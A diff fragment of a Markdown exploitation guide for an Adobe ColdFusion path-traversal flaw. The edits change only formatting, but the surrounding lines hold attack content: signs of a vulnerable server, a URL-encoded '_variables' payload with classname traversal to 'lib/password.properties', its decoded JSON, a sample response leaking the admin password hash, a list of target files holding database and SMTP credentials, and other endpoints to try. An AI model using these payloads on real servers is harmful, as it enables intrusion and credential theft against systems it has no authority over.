@@ -11,7 +11,7 @@ Adobe ColdFusion 2018 Update 15 and earlier, 2021 Update 5 and earlier — CVE-2
 ## Indicators of Vulnerability
 
 | Signal | Example |
-|--------|---------|
+| -------- | --------- |
 | URL paths with `/CFIDE/` | `/CFIDE/administrator/index.cfm` |
 | `.cfm` or `.cfc` extensions | `/index.cfm`, `/api/service.cfc` |
 | `/cf_scripts/` in page source | `<script src="/cf_scripts/scripts/...">` |
@@ -46,6 +46,7 @@ _variables=%7b%22_metadata%22%3a%7b%22classname%22%3a%22i/../lib/password.proper
 ```
 
 Decoded `_variables`:
+
 ```json
 {
   "_metadata": {
@@ -56,6 +57,7 @@ Decoded `_variables`:
 ```
 
 Response:
+
 ```
 password=1B3C0648D519755588B7CE5BDBFD4A88E6C7998AF32309665E6966932720F3BA
 ```
@@ -65,7 +67,7 @@ password=1B3C0648D519755588B7CE5BDBFD4A88E6C7998AF32309665E6966932720F3BA
 ## Files to Target via classname Traversal
 
 | File | Path | Contents |
-|------|------|----------|
+| ------ | ------ | ---------- |
 | Admin password hash | `i/../lib/password.properties` | SHA-256 admin hash |
 | Datasource config | `i/../lib/neo-datasource.xml` | DB connection strings, creds |
 | Mail server | `i/../lib/neo-mail.xml` | SMTP creds |
@@ -77,6 +79,7 @@ password=1B3C0648D519755588B7CE5BDBFD4A88E6C7998AF32309665E6966932720F3BA
 Adjust depth (`../../`) per CFC location.
 
 **Alternative CFC endpoints:**
+
 ```
 /cf_scripts/scripts/ajax/ckeditor/plugins/filemanager/iedit.cfc
 /CFIDE/wizards/common/utils.cfc
